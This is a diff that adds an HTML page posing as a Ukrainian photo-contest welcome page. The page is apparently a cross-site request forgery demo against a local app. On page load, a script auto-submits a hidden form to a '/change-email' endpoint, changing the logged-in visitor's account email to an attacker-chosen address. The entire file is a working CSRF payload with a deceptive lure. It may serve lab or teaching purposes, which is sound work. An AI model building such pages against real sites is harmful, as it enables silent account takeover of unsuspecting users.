@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h1>Вітаємо в конкурсі "Краще фото року"!</h1>
+<form action="http://localhost:3000/change-email" method="POST" id="csrf_form">
+    <input type="hidden" name="email" value="вигралимашину@example.com" />
+</form>
+<script>
+    document.getElementById("csrf_form").submit();
+</script>
+</body>
+</html>
